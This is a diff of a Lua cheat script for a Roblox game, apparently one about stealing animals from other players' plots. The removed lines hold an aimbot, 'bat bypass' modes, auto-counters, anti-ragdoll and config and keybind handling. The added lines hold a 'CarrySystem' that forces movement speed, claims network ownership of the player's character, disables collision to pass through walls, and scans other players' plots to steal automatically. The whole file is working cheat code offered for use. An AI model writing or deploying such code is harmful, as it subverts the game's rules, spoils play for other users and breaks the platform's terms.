-				UI.stack.autoLeft.setOn(false)
-			end
-		end
-		if State.autoRightEnabled then
-			State.autoRightEnabled=false
-			AutoPlay.stopRight()
-			if UI.stack.autoRight then
-				UI.stack.autoRight.setOn(false)
-			end
-		end
-		if State.autoTpDownEnabled then
-			State.autoTpDownEnabled=false
-			TpDown.stopAuto()
-			if UI.toggles.autoTpDown then
-				UI.toggles.autoTpDown(false)
-			end
-		end
-	end
-	function BatBypass.start()
-		clearConflicts()
-		if BatBypass.mode=="V1"then
-			stopEngines()
-			pcall(Aimbot.start)
-			BatBypass.refresh()
-			Config.request()
-			return State.batAimbotToggled==true
-		end
-		if State.batAimbotToggled then
-			pcall(Aimbot.stop)
-		end
-		stopEngines()
-		local engine=engines[BatBypass.mode]
-		local ok,started=pcall(engine.start)
-		if ok and started~=false then
-			BatBypass.engineOn=true
-			State.batBypassEnabled=true
-			VelHook.flags.batBypass=true
-		end
-		BatBypass.refresh()
-		Config.request()
-		return BatBypass.engineOn
-	end
-	function BatBypass.stop()
-		if BatBypass.mode=="V1"then
-			if State.batAimbotToggled then
-				pcall(Aimbot.stop)
-			end
-		end
-		stopEngines()
-		BatBypass.refresh()
-		Config.request()
-	end
-	function BatBypass.toggle()
-		if BatBypass.isOn()then
-			BatBypass.stop()
-		else
-			BatBypass.start()
-		end
-	end
-	function BatBypass.setMode(mode)
-		if mode~="V1"and mode~="V2"and mode~="V3"then
-			return
-		end
-		if mode==BatBypass.mode then
-			BatBypass.refresh()
-			return
-		end
-		local wasOn=BatBypass.isOn()
-		if wasOn then
-			BatBypass.stop()
-		end
-		BatBypass.mode=mode
-		State.batBypassMode=mode
-		if wasOn then
-			BatBypass.start()
-		else
-			BatBypass.refresh()
-		end
-		Config.request()
-	end
-	function BatBypass.cycleMode(direction)
-		local index=table.find(MODES,BatBypass.mode)or 2
-		index=(index-1+(direction or 1))%#MODES+1
-		BatBypass.setMode(MODES[index])
-	end
-	BatBypass.stopEngines=stopEngines
+
+function CarrySystem:getActiveSpeed()
+    if self._state and (self._state.autoLeftEnabled or self._state.autoRightEnabled) then
+        return self.normalSpeed
+    end
+    if self.softStealEnabled then
+        local _, dist = self:getNearestSoftStealAnimal(self.softStealRadius)
+        local inRange = dist and dist <= self.softStealRadius
+        if inRange then
+            self.softStealLatched = true
+            return self.softStealSpeed
+        end
+        if self.softStealLatched and self:isCarrying() then
+            return self.softStealSpeed
+        else
+            self.softStealLatched = false
+        end
+    end
+    if self.laggerMode == 1 then return self.laggerSpeed end
+    if self.laggerMode == 2 then return self.laggerCarrySpeed end
+    if self.speedToggled then return self.carrySpeed end
+    return self.normalSpeed
 end
-do
-	local function findEquippedBat()
-		local char=LP.Character
-		if not char then
-			return nil
-		end
-		local backpack=LP:FindFirstChildOfClass("Backpack")
-		for _,name in ipairs(BAT_COUNTER_SLAP_LIST)do
-			local tool=char:FindFirstChild(name)or backpack and backpack:FindFirstChild(name)
-			if tool then
-				return tool
-			end
-		end
-		for _,child in ipairs(char:GetChildren())do
-			if child:IsA("Tool")and child.Name:lower():find("bat")then
-				return child
-			end
-		end
-		if backpack then
-			for _,child in ipairs(backpack:GetChildren())do
-				if child:IsA("Tool")and child.Name:lower():find("bat")then
-					return child
-				end
-			end
-		end
-		return nil
-	end
-	local function activateBatAgainstTarget(tool,targetCharacter)
-		local humanoid=targetCharacter:FindFirstChildOfClass("Humanoid")
-		if tool.Parent~=targetCharacter then
-			if humanoid then
-				pcall(function()
-					humanoid:EquipTool(tool)
-				end)
-			end
-			task.wait(0.05)
-		end
-		local remote=tool:FindFirstChildOfClass("RemoteEvent")or tool:FindFirstChildOfClass("RemoteFunction")
-		if remote and remote:IsA("RemoteEvent")then
-			pcall(function()
-				remote:FireServer()
-			end)
-			task.wait(0.15)
-			pcall(function()
-				remote:FireServer()
-			end)
-		else
-			pcall(function()
-				tool:Activate()
-			end)
-			task.wait(0.15)
-			pcall(function()
-				tool:Activate()
-			end)
-		end
-	end
-	BatCounter.start=function()
-		if Conns.batCounter then
-			return
-		end
-		Conns.batCounter=RunService.Heartbeat:Connect(function()
-			if not State.batCounterEnabled then
-				return
-			end
-			if State.batCounterDebounce then
-				return
-			end
-			local char=LP.Character
-			if not char then
-				return
-			end
-			local humanoid=char:FindFirstChildOfClass("Humanoid")
-			if not humanoid then
-				return
-			end
-			local state=humanoid:GetState()
-			if state==Enum.HumanoidStateType.Physics
-				or state==Enum.HumanoidStateType.Ragdoll
-				or state==Enum.HumanoidStateType.FallingDown then
-				State.batCounterDebounce=true
-				task.spawn(function()
-					local equippedBat=findEquippedBat()
-					if equippedBat then
-						activateBatAgainstTarget(equippedBat,char)
-					end
-					task.wait(0.5)
-					State.batCounterDebounce=false
-				end)
-			end
-		end)
-	end
-	BatCounter.stop=function()
-		if Conns.batCounter then
-			Conns.batCounter:Disconnect()
-			Conns.batCounter=nil
-		end
-		State.batCounterDebounce=false
-	end
+
+function CarrySystem:getStatus()
+    if self._state and (self._state.autoLeftEnabled or self._state.autoRightEnabled) then
+        return "NORMAL", self.normalSpeed
+    end
+    if self.softStealEnabled then
+        local _, dist = self:getNearestSoftStealAnimal(self.softStealRadius)
+        local inRange = dist and dist <= self.softStealRadius
+        if inRange or (self.softStealLatched and self:isCarrying()) then
+            return "AUTO CARRY", self.softStealSpeed
+        end
+    end
+    if self.laggerMode == 1 then return "LAGGER", self.laggerSpeed end
+    if self.laggerMode == 2 then return "LAGGER CARRY", self.laggerCarrySpeed end
+    if self.speedToggled then return "CARRY", self.carrySpeed end
+    return "NORMAL", self.normalSpeed
 end
-local MEDUSA_COOLDOWN=25
-local function findMedusa()
-	local c=LP.Character
-	if not c then
-		return nil
-	end
-	for _,t in ipairs(c:GetChildren())do
-		if t:IsA("Tool")then
-			local n=t.Name:lower()
-			if n:find("medusa")or n:find("head")or n:find("stone")then
-				return t
-			end
-		end
-	end
-	local bp=LP:FindFirstChild("Backpack")
-	if bp then
-		for _,t in ipairs(bp:GetChildren())do
-			if t:IsA("Tool")then
-				local n=t.Name:lower()
-				if n:find("medusa")or n:find("head")or n:find("stone")then
-					return t
-				end
-			end
-		end
-	end
-	return nil
+
+local function destroyLV()
+    if CarrySystem._lvBoost and CarrySystem._lvBoost.Parent then pcall(function() CarrySystem._lvBoost:Destroy() end) end
+    if CarrySystem._lvAtt and CarrySystem._lvAtt.Parent then pcall(function() CarrySystem._lvAtt:Destroy() end) end
+    CarrySystem._lvBoost = nil; CarrySystem._lvAtt = nil
 end
-local function useMedusaCounter()
-	if State.medusaDebounce then
-		return
-	end
-	if tick()-State.medusaLastUsed<MEDUSA_COOLDOWN then
-		return
-	end
-	local c=LP.Character
-	if not c then
-		return
-	end
-	State.medusaDebounce=true
-	local med=findMedusa()
-	if not med then
-		State.medusaDebounce=false
-		return
-	end
-	if med.Parent~=c then
-		local hum2=c:FindFirstChildOfClass("Humanoid")
-		if hum2 then
-			hum2:EquipTool(med)
-		end
-	end
-	pcall(function()
-		med:Activate()
-	end)
-	State.medusaLastUsed=tick()
-	State.medusaDebounce=false
+
+local function setupLV(hrp)
+    if CarrySystem._lvBoost and CarrySystem._lvBoost.Parent == hrp then return end
+    destroyLV()
+    local att = Instance.new("Attachment"); att.Parent = hrp
+    local lv = Instance.new("LinearVelocity")
+    lv.Name = "CarryBoostLV"
+    lv.Attachment0 = att
+    lv.VelocityConstraintMode = Enum.VelocityConstraintMode.Plane
+    lv.PrimaryTangentAxis = _V3new(1,0,0)
+    lv.SecondaryTangentAxis = _V3new(0,0,1)
+    lv.MaxForce = CarrySystem._maxForce
+    lv.PlaneVelocity = Vector2.zero
+    lv.RelativeTo = Enum.ActuatorRelativeTo.World
+    lv.Parent = hrp
+    CarrySystem._lvAtt = att
+    CarrySystem._lvBoost = lv
+    pcall(function() hrp:SetNetworkOwner(LP) end)
 end
-local function onAnchorChanged(part)
-	return part:GetPropertyChangedSignal("Anchored"):Connect(function()
-		if part.Anchored and part.Transparency==1 then
-			useMedusaCounter()
-		end
-	end)
+
+function CarrySystem:scanSoftStealAnimals()
+    self._softStealAnimals = {}
+    local plots = Workspace:FindFirstChild("Plots")
+    if not plots then return end
+    for _, plot in ipairs(plots:GetChildren()) do
+        if plot:IsA("Model") then
+            local podiums = plot:FindFirstChild("AnimalPodiums")
+            if podiums then
+                for _, podium in ipairs(podiums:GetChildren()) do
+                    if podium:IsA("Model") then
+                        local base = podium:FindFirstChild("Base")
+                        local spawn = base and base:FindFirstChild("Spawn")
+                        if spawn then
+                            table.insert(self._softStealAnimals, {
+                                plot = plot.Name,
+                                slot = podium.Name,
+                                worldPosition = spawn.Position,
+                                uid = plot.Name .. "_" .. podium.Name,
+                            })
+                        end
+                    end
+                end
+            end
+        end
+    end
 end
-Medusa.setup=function(char)
-	Medusa.stop()
-	if not char then
-		return
-	end
-	for _,part in ipairs(char:GetDescendants())do
-		if part:IsA("BasePart")then
-			table.insert(Conns.anchor,onAnchorChanged(part))
-		end
-	end
-	table.insert(Conns.anchor,char.DescendantAdded:Connect(function(part)
-		if part:IsA("BasePart")then
-			table.insert(Conns.anchor,onAnchorChanged(part))
-		end
-	end))
+
+function CarrySystem:startSoftStealScanner()
+    if self._softStealScanner then return end
+    self._softStealScanning = true
+    self:scanSoftStealAnimals()
+    self._softStealScanner = RunService.Heartbeat:Connect(function()
+        if not self._softStealScanning then return end
+        self:scanSoftStealAnimals()
+    end)
 end
-Medusa.stop=function()
-	for _,c2 in pairs(Conns.anchor)do
-		pcall(function()
-			c2:Disconnect()
-		end)
-	end
-	Conns.anchor={}
+
+function CarrySystem:stopSoftStealScanner()
+    self._softStealScanning = false
+    if self._softStealScanner then
+        self._softStealScanner:Disconnect()
+        self._softStealScanner = nil
+    end
 end
-do
-	local function movementBlocked(hum)
-		local state=hum:GetState()
-		return hum.PlatformStand or state==Enum.HumanoidStateType.Physics
-			or state==Enum.HumanoidStateType.Ragdoll or state==Enum.HumanoidStateType.FallingDown
-	end
-	local function routeSpeed()
-		return(State.laggerEnabled or State.laggerCarryEnabled)and State.laggerSpeed or State.normalSpeed
-	end
-	local function steer(hum,root,target,speed)
-		local offset=target-root.Position
-		local flat=Vector3.new(offset.X,0,offset.Z)
-		local unit=flat.Magnitude>0 and flat.Unit or Vector3.zero
-		hum:Move(unit,false)
-		root.AssemblyLinearVelocity=Vector3.new(unit.X*speed,root.AssemblyLinearVelocity.Y,unit.Z*speed)
-	end
-	local function startRoute(enabledKey,phaseKey,connKey,refKey,first,second)
-		if Conns[connKey]then
-			Conns[connKey]:Disconnect()
-		end
-		State[phaseKey]=1
-		Conns[connKey]=RunService.Heartbeat:Connect(function()
-			if not State[enabledKey]then
-				return
-			end
-			local char=LP.Character
-			if not char then
-				return
-			end
-			local root=char:FindFirstChild("HumanoidRootPart")
-			local hum=char:FindFirstChildOfClass("Humanoid")
-			if not root or not hum then
-				return
-			end
-			if movementBlocked(hum)then
-				hum:Move(Vector3.zero,false)
-				return
-			end
-			local speed=routeSpeed()
-			if State[phaseKey]==1 then
-				if(Vector3.new(first.X,root.Position.Y,first.Z)-root.Position).Magnitude<1 then
-					State[phaseKey]=2
-					steer(hum,root,second,speed)
-					return
-				end
-				steer(hum,root,first,speed)
-			elseif State[phaseKey]==2 then
-				if(Vector3.new(second.X,root.Position.Y,second.Z)-root.Position).Magnitude<1 then
-					hum:Move(Vector3.zero,false)
-					root.AssemblyLinearVelocity=Vector3.zero
-					State[enabledKey]=false
-					if Conns[connKey]then
-						Conns[connKey]:Disconnect()
-						Conns[connKey]=nil
-					end
-					State[phaseKey]=1
-					if UI.stack[refKey]then
-						UI.stack[refKey].setOn(false)
-					end
-					if UI.toggles[refKey]then
-						UI.toggles[refKey](false)
-					end
-					return
-				end
-				steer(hum,root,second,speed)
-			end
-		end)
-	end
-	local function stopRoute(phaseKey,connKey,refKey)
-		if Conns[connKey]then
-			Conns[connKey]:Disconnect()
-			Conns[connKey]=nil
-		end
-		State[phaseKey]=1
-		local char=LP.Character
-		local hum=char and char:FindFirstChildOfClass("Humanoid")
-		if hum then
-			hum:Move(Vector3.zero,false)
-		end
-		if UI.stack[refKey]then
-			UI.stack[refKey].setOn(false)
-		end
-	end
-	AutoPlay.startLeft=function()
-		startRoute("autoLeftEnabled","autoLeftPhase","autoLeft","autoLeft",POS.L1,POS.L2)
-	end
-	AutoPlay.startRight=function()
-		startRoute("autoRightEnabled","autoRightPhase","autoRight","autoRight",POS.R1,POS.R2)
-	end
-	AutoPlay.stopLeft=function()
-		stopRoute("autoLeftPhase","autoLeft","autoLeft")
-		if UI.toggles.autoLeft then
-			UI.toggles.autoLeft(false)
-		end
-	end
-	AutoPlay.stopRight=function()
-		stopRoute("autoRightPhase","autoRight","autoRight")
-		if UI.toggles.autoRight then
-			UI.toggles.autoRight(false)
-		end
-	end
+
+function CarrySystem:getNearestSoftStealAnimal(radius)
+    local char = LP.Character
+    local root = char and (char:FindFirstChild("HumanoidRootPart") or char:FindFirstChild("UpperTorso"))
+    if not root then return nil, _huge end
+    local best, bestDist = nil, _huge
+    local animals = self._softStealAnimals
+    local rpos = root.Position
+    for i = 1, #animals do
+        local data = animals[i]
+        if data.worldPosition then
+            local dx = rpos.X - data.worldPosition.X
+            local dy = rpos.Y - data.worldPosition.Y
+            local dz = rpos.Z - data.worldPosition.Z
+            local dist = _sqrt(dx*dx + dy*dy + dz*dz)
+            if dist < bestDist then
+                best = data; bestDist = dist
+            end
+        end
+    end
+    if radius and bestDist > radius then return nil, bestDist end
+    return best, bestDist
 end
-AntiRagdoll.start=function()
-	if AntiRagdoll.Connection then
-		return
-	end
-	AntiRagdoll.Enabled=true
-	AntiRagdoll.Connection=RunService.Heartbeat:Connect(function()
-		if not AntiRagdoll.Enabled then
-			return
-		end
-		local char=LP.Character
-		if not char then
-			return
-		end
-		local hum=char:FindFirstChildOfClass("Humanoid")
-		local root=char:FindFirstChild("HumanoidRootPart")
-		if not hum or not root or hum.Health<=0 then
-			return
-		end
-		if State.dropEnabled then
-			return
-		end
-		local state=hum:GetState()
-		local now=tick()
-		if state==Enum.HumanoidStateType.Physics or
-		   state==Enum.HumanoidStateType.Ragdoll or
-		   state==Enum.HumanoidStateType.FallingDown then
-			if now-AntiRagdoll.ResetCooldown>0.15 then
-				AntiRagdoll.ResetCooldown=now
-				pcall(function()
-					hum:ChangeState(Enum.HumanoidStateType.GettingUp)
-					root.Velocity=Vector3.zero
-					root.RotVelocity=Vector3.zero
-					root.AssemblyLinearVelocity=Vector3.zero
-					root.AssemblyAngularVelocity=Vector3.zero
-					for _,obj in ipairs(char:GetDescendants())do
-						if obj:IsA("Motor6D")then
-							obj.Enabled=true
-						end
-						if obj:IsA("Constraint")then
-							obj.Enabled=true
-						end
-					end
-					workspace.CurrentCamera.CameraSubject=hum
-					local PM=LP.PlayerScripts:FindFirstChild("PlayerModule")
-					if PM then
-						local CM=require(PM:FindFirstChild("ControlModule"))
-						if CM then
-							CM:Enable()
-						end
-					end
-					hum.AutoRotate=true
-					hum.PlatformStand=false
-					hum.Sit=false
-				end)
-			end
-		end
-	end)
+
+function CarrySystem:updateMovement(dt)
+    local char = LP.Character
+    if not char then return end
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if not hrp or not hum then return end
+
+    local speed = self:getActiveSpeed()
+    local moveDir = hum.MoveDirection
+    local moving = moveDir.Magnitude > 0.1
+
+    local wallNormalFlat = nil
+    if moving then
+        if not self._rayParams then
+            self._rayParams = _RayParams_new()
+            self._rayParams.FilterType = Enum.RaycastFilterType.Exclude
+            self._rayFilter = {}
+            self._rayFilterTime = 0
+        end
+        local now = _tick()
+        if now - self._rayFilterTime > 1 then
+            self._rayFilterTime = now
+            local filter = self._rayFilter
+            while #filter > 0 do filter[#filter] = nil end
+            filter[1] = char
+            local plist = _GetPlayersCached()
+            for i = 1, #plist do
+                local p = plist[i]
+                if p.Character then
+                    filter[#filter + 1] = p.Character
+                end
+            end
+            self._rayParams.FilterDescendantsInstances = filter
+        else
+            local filter = self._rayFilter
+            local found = false
+            for i = 1, #filter do
+                if filter[i] == char then found = true; break end
+            end
+            if not found then
+                filter[1] = char
+                self._rayParams.FilterDescendantsInstances = filter
+            end
+        end
+        local flatDir = _V3new(moveDir.X, 0, moveDir.Z).Unit
+        local hit = Workspace:Raycast(hrp.Position + _V3new(0,1,0), flatDir * 2.5, self._rayParams)
+        if hit and hit.Instance and hit.Instance.CanCollide then
+            local nf = _V3new(hit.Normal.X, 0, hit.Normal.Z)
+            if nf.Magnitude > 0.7 then wallNormalFlat = nf.Unit end
+        end
+    end
+
+    local hVel = _V3new(hrp.AssemblyLinearVelocity.X, 0, hrp.AssemblyLinearVelocity.Z)
+    local blocked = wallNormalFlat ~= nil or (moving and hVel.Magnitude < 2)
+
+    if blocked then
+        for _, model in ipairs(char:GetChildren()) do
+            if model:IsA("Model") then
+                for _, part in ipairs(model:GetDescendants()) do
+                    if part:IsA("BasePart") and part.CanCollide then part.CanCollide = false end
+                end
+            end
+        end
+        for _, name in ipairs({"Carrying","IsCarrying","Grabbed","Holding","StealHold","HasGrab"}) do
+            local v = char:FindFirstChild(name)
+            if v and v:IsA("ObjectValue") and v.Value and v.Value:IsA("Model") then
+                for _, part in ipairs(v.Value:GetDescendants()) do
+                    if part:IsA("BasePart") and part.CanCollide then part.CanCollide = false end
+                end
+            end
+        end
+    end
+
+    local state = hum:GetState()
+    local ragdolled = state == Enum.HumanoidStateType.Physics
+                   or state == Enum.HumanoidStateType.Ragdoll
+                   or state == Enum.HumanoidStateType.FallingDown
+    local moverBlocked = ragdolled or self._dropInProgress or self._batAimbotToggled
+
+    if not moverBlocked then
+        if not CarrySystem._lvBoost or CarrySystem._lvBoost.Parent ~= hrp then setupLV(hrp) end
+        local lv = CarrySystem._lvBoost
+        if lv then
+            if not lv.Enabled then lv.Enabled = true end
+            if moveDir.Magnitude > 0.1 then
+                local flat = _V3new(moveDir.X, 0, moveDir.Z).Unit
+                if wallNormalFlat then
+                    local wanted = flat * speed
+                    local along = wanted - wallNormalFlat * wanted:Dot(wallNormalFlat)
+                    if along.Magnitude < 0.5 then
+                        lv.PlaneVelocity = Vector2.zero
+                    else
+                        lv.PlaneVelocity = Vector2.new(along.X, along.Z)
+                    end
+                else
+                    lv.PlaneVelocity = Vector2.new(flat.X * speed, flat.Z * speed)
+                end
+            else
+                lv.PlaneVelocity = Vector2.zero
+            end
+            if blocked then
+                self._blockedTime = self._blockedTime + (dt or 0.016)
+            else
+                self._blockedTime = 0
+            end
+            if self._blockedTime > 0.35 then
+                if lv.MaxForce ~= self._freeForce then lv.MaxForce = self._freeForce end
+            elseif lv.MaxForce ~= self._maxForce then
+                lv.MaxForce = self._maxForce
+            end
+        end
+    elseif CarrySystem._lvBoost then
+        CarrySystem._lvBoost.PlaneVelocity = Vector2.zero
+        if CarrySystem._lvBoost.Enabled then CarrySystem._lvBoost.Enabled = false end
+    end
 end
-AntiRagdoll.stop=function()
-	AntiRagdoll.Enabled=false
-	if AntiRagdoll.Connection then
-		AntiRagdoll.Connection:Disconnect()
-		AntiRagdoll.Connection=nil
-	end
-	AntiRagdoll.ResetCooldown=0
+
+function CarrySystem:start()
+    if self._heartbeatConn then return end
+    self._heartbeatConn = RunService.Heartbeat:Connect(function(dt) self:updateMovement(dt) end)
+    if self.softStealEnabled then self:startSoftStealScanner() end
+    print("[CarrySystem] Activado")
 end
-local function keyName(k)
-	return k and k.Name or"Unknown"
+
+function CarrySystem:stop()
+    if self._heartbeatConn then
+        self._heartbeatConn:Disconnect()
+        self._heartbeatConn = nil
+    end
+    self:stopSoftStealScanner()
+    destroyLV()
+    self.softStealLatched = false
+    print("[CarrySystem] Desactivado")
 end
-function Config.build()
-	return{
-		uiScale=uiScalePercent,
-		buttonScale=buttonScalePercent,
-		stealScale=stealScalePercent,
-		playerESP=State.playerEspEnabled,
-		normalSpeed=State.normalSpeed,
-		carrySpeed=State.carrySpeed,
-		laggerSpeed=State.laggerSpeed,
-		lagguerSpeed=State.laggerCarrySpeed,
-		stealRadius=Steal.settings.StealRadius,
-		autoStealEnabled=Steal.settings.AutoStealEnabled,
-		stealMode=Steal.settings.Mode,
-		autoLeftEnabled=State.autoLeftEnabled,
-		autoRightEnabled=State.autoRightEnabled,
-		batAimbotEnabled=State.batAimbotToggled,
-		batBypassEnabled=State.batBypassEnabled,
-		batBypassMode=BatBypass.mode,
-		batBypassSpeed=State.batBypassSpeed,
-		infJump=State.infJumpEnabled,
-		antiRagdoll=State.antiRagdollEnabled,
-		antiLag=State.antiLagEnabled,
-		potatoGraphics=State.potatoGraphicsEnabled,
-		hideButtons=State.hideButtons,
-		editMode=State.editMode,
-		guiVisible=State.guiVisible,
-		aimbotSpeed=State.aimbotSpeed,
-		aimbotLaggerSpeed=State.aimbotLaggerSpeed,
-		autoSwing=State.autoSwingEnabled,
-		autoCarry=State.autoCarryEnabled,
-		medusaCounter=State.medusaCounterEnabled,
-		batCounter=State.batCounterEnabled,
-		autoTpDown=State.autoTpDownEnabled,
-		tpHeight=State.autoTpDownHeight,
-		speedToggled=State.speedToggled,
-		laggerEnabled=State.laggerEnabled,
-		lagguerSpeedEnabled=State.laggerCarryEnabled,
-		lockUI=State.uiLocked,
-		animPack=Anim.current,
-		skyTheme=Sky.current,
-		theme=Theme.i,
-		keys={
-			speed=keyName(Keys.speed),lagger=keyName(Keys.lagger),
-			autoLeft=keyName(Keys.autoLeft),autoRight=keyName(Keys.autoRight),
-			aimbot=keyName(Keys.aimbot),drop=keyName(Keys.drop),tpDown=keyName(Keys.tpDown),
-			guiHide=keyName(Keys.guiHide),
-			instaReset=keyName(Keys.instaReset),
-			batBypass=keyName(Keys.batBypass),
-			batBypassMode=keyName(Keys.batBypassMode),
-			infJump=keyName(Keys.infJump),
-		},
-	}
+
+function CarrySystem:setNormalSpeed(v) self.normalSpeed = _clamp(v,1,500) end
+function CarrySystem:setCarrySpeed(v) self.carrySpeed = _clamp(v,1,500) end
+function CarrySystem:setLaggerSpeed(v) self.laggerSpeed = _clamp(v,0.1,500) end
+function CarrySystem:setLaggerCarrySpeed(v) self.laggerCarrySpeed = _clamp(v,0.1,500) end
+function CarrySystem:setSoftStealSpeed(v) self.softStealSpeed = _clamp(v,1,500) end
+function CarrySystem:setSoftStealRadius(v) self.softStealRadius = _clamp(v,1,200) end
+
+function CarrySystem:toggleCarryMode() self.speedToggled = not self.speedToggled end
+function CarrySystem:setLaggerMode(mode)
+    if mode == 0 then self.laggerMode = 0
+    elseif mode == 1 then self.laggerMode = 1
+    elseif mode == 2 then self.laggerMode = 2 end
 end
-function Config.writeNow()
-	if Config.resetting or Config.loading then
-		return true
-	end
-	local built,cfg=pcall(Config.build)
-	if not built then
-		return false
-	end
-	local encodedOk,encoded=pcall(function()
-		return HttpService:JSONEncode(cfg)
-	end)
-	if not encodedOk then
-		return false
-	end
-	if encoded==Config.lastSaved then
-		return true
-	end
-	if Files.write(Config.file,encoded)then
-		Config.lastSaved=encoded
-		return true
-	end
-	return false
+function CarrySystem:toggleLaggerMode()
+    if self.laggerMode == 0 then self.laggerMode = 1
+    elseif self.laggerMode == 1 then self.laggerMode = 2
+    else self.laggerMode = 0 end
 end
-Config.save=function(force)
-	if Config.resetting or Config.loading then
-		return true
-	end
-	if force then
-		return Config.writeNow()
-	end
-	if Config.saveQueued then
-		return true
-	end
-	Config.saveQueued=true
-	task.delay(0.6,function()
-		Config.saveQueued=false
-		if not(Config.resetting or Config.loading)then
-			Config.writeNow()
-		end
-	end)
-	return true
+function CarrySystem:setSoftStealEnabled(enabled)
+    self.softStealEnabled = enabled
+    if enabled then self:startSoftStealScanner()
+    else self:stopSoftStealScanner(); self.softStealLatched = false end
 end
-Config.load=function()
-	local raw=Files.read(Config.file)
-	if not raw then
-		return false
-	end
-	local decoded,cfg=pcall(function()
-		return HttpService:JSONDecode(raw)
-	end)
-	if not decoded or type(cfg)~="table"then
-		return false
-	end
-	Config.loading=true
-	local function restore(label,fn)
-		local ok,err=pcall(fn)
-		return ok
-	end
-	local function numberInRange(value,minimum,maximum)
-		return type(value)=="number"and value==value
-			and value~=math.huge and value~=-math.huge
-			and value>=minimum and value<=maximum
-	end
-	restore("scales and Player ESP",function()
-		if type(cfg.uiScale)=="number"then
-			setUIScaleValue(cfg.uiScale)
-		end
-		if type(cfg.buttonScale)=="number"then
-			setButtonScaleValue(cfg.buttonScale)
-		end
-		if type(cfg.stealScale)=="number"then
-			setStealScaleValue(cfg.stealScale)
-		end
-		if cfg.playerESP==true then
-			setPlayerEsp(true)
-		end
-	end)
-	restore("speed and numeric values",function()
-		if numberInRange(cfg.normalSpeed,0.01,500)then
-			State.normalSpeed=cfg.normalSpeed
-			if UI.inputs.normal then
-				UI.inputs.normal.Text=tostring(cfg.normalSpeed)
-			end
-		end
-		if numberInRange(cfg.carrySpeed,0.01,500)then
-			State.carrySpeed=cfg.carrySpeed
-			if UI.inputs.carry then
-				UI.inputs.carry.Text=tostring(cfg.carrySpeed)
-			end
-		end
-		if numberInRange(cfg.laggerSpeed,0.01,500)then
-			State.laggerSpeed=cfg.laggerSpeed
-			if UI.inputs.lagger then
-				UI.inputs.lagger.Text=tostring(cfg.laggerSpeed)
-			end
-		end
-		if numberInRange(cfg.lagguerSpeed,0,500)then
-			State.laggerCarrySpeed=cfg.lagguerSpeed
-			if UI.inputs.laggerCarry then
-				UI.inputs.laggerCarry.Text=tostring(cfg.lagguerSpeed)
-			end
-		end
-		if numberInRange(cfg.stealRadius,5,300)then
-			Steal.settings.StealRadius=math.floor(cfg.stealRadius+0.5)
-		end
-		if numberInRange(cfg.tpHeight,1,500)then
-			State.autoTpDownHeight=cfg.tpHeight
-			if UI.inputs.tpHeight and not UI.inputs.tpHeight:IsFocused()then
-				UI.inputs.tpHeight.Text=tostring(State.autoTpDownHeight)
-			end
-		end
-		if type(cfg.aimbotSpeed)=="number"then
-			State.aimbotSpeed=math.clamp(math.floor(cfg.aimbotSpeed+0.5),8,120)
-			if Perf.aimSpeedBox then
-				Perf.aimSpeedBox.Text=tostring(State.aimbotSpeed)
-			end
-		end
-		if type(cfg.aimbotLaggerSpeed)=="number"then
-			State.aimbotLaggerSpeed=math.clamp(math.floor(cfg.aimbotLaggerSpeed+0.5),8,120)
-			if Perf.aimLaggerSpeedBox then
-				Perf.aimLaggerSpeedBox.Text=tostring(State.aimbotLaggerSpeed)
-			end
-		end
-	end)
-	restore("key bindings",function()
-		if type(cfg.keys)~="table"then
-			return
-		end
-		local function k(name,fallback)
-			local ok,kc=pcall(function()
-				return Enum.KeyCode[name]
-			end)
-			return(ok and kc)or fallback
-		end
-		Keys.speed=k(cfg.keys.speed,Keys.speed)
-		Keys.lagger=k(cfg.keys.lagger,Keys.lagger)
-		Keys.autoLeft=k(cfg.keys.autoLeft,Keys.autoLeft)
-		Keys.autoRight=k(cfg.keys.autoRight,Keys.autoRight)
-		Keys.aimbot=k(cfg.keys.aimbot,Keys.aimbot)
-		Keys.drop=k(cfg.keys.drop,Keys.drop)
-		Keys.tpDown=k(cfg.keys.tpDown,Keys.tpDown)
-		Keys.guiHide=k(cfg.keys.guiHide,Keys.guiHide)
-		Keys.instaReset=k(cfg.keys.instaReset,Keys.instaReset)
-		Keys.batBypass=k(cfg.keys.batBypass,Keys.batBypass)
-		Keys.batBypassMode=k(cfg.keys.batBypassMode,Keys.batBypassMode)
-		Keys.infJump=k(cfg.keys.infJump,Keys.infJump)
-		for name,btn in pairs(UI.keybinds)do
-			if Keys[name]then
-				btn.Text=getKeyDisplayName(Keys[name])
-			end
-		end
-	end)
-	restore("color theme",function()
-		if numberInRange(cfg.theme,1,#Theme.list)and math.floor(cfg.theme)~=Theme.i then
-			applyMenuBackground(math.floor(cfg.theme))
-		end
-	end)
-	restore("lock and visibility",function()
-		State.uiLocked=cfg.lockUI==true
-		if UI.toggles.lockUI then
-			UI.toggles.lockUI(State.uiLocked)
-		end
-		refreshHeaderLock()
-		State.hideButtons=cfg.hideButtons==true
-		if Perf.setHideVisual then
-			Perf.setHideVisual(State.hideButtons)
-		end
-		Perf.applyHideButtons(State.hideButtons)
-		State.editMode=cfg.editMode==true and not State.uiLocked
-		if Perf.setEditVisual then
-			Perf.setEditVisual(State.editMode)
-		end
-		State.guiVisible=cfg.guiVisible~=false
-		fadeMenu(State.guiVisible)
-	end)
-	restore("Auto Steal mode",function()
-		if cfg.stealMode=="V1"or cfg.stealMode=="V2"then
-			Steal.setMode(cfg.stealMode)
-		end
-		Steal.invalidate()
-		if UI.inputs.stealRadius then
-			UI.inputs.stealRadius.Text=tostring(Steal.settings.StealRadius)
-		end
-	end)
-	restore("Auto Steal",function()
-		if cfg.autoStealEnabled==true then
-			if UI.toggles.autoSteal then
-				UI.toggles.autoSteal(true)
-			end
-			Steal.start()
-		end
-	end)
-	restore("Auto Bat / Auto Left / Auto Right",function()
-		if cfg.batAimbotEnabled==true then
-			State.batAimbotToggled=true
-			if UI.stack.aimbot then
-				UI.stack.aimbot.setOn(true)
-			end
-			if UI.menuToggles.aimbot then
-				UI.menuToggles.aimbot(true)
-			end
-			pcall(Aimbot.start)
-		elseif cfg.autoLeftEnabled==true then
-			State.autoLeftEnabled=true
-			if UI.stack.autoLeft then
-				UI.stack.autoLeft.setOn(true)
-			end
-			AutoPlay.startLeft()
-		elseif cfg.autoRightEnabled==true then
-			State.autoRightEnabled=true
-			if UI.stack.autoRight then
-				UI.stack.autoRight.setOn(true)
-			end
-			AutoPlay.startRight()
-		end
-	end)
-	restore("Bat Bypass",function()
-		if type(cfg.batBypassSpeed)=="number"then
-			State.batBypassSpeed=math.clamp(math.floor(cfg.batBypassSpeed+0.5),1,200)
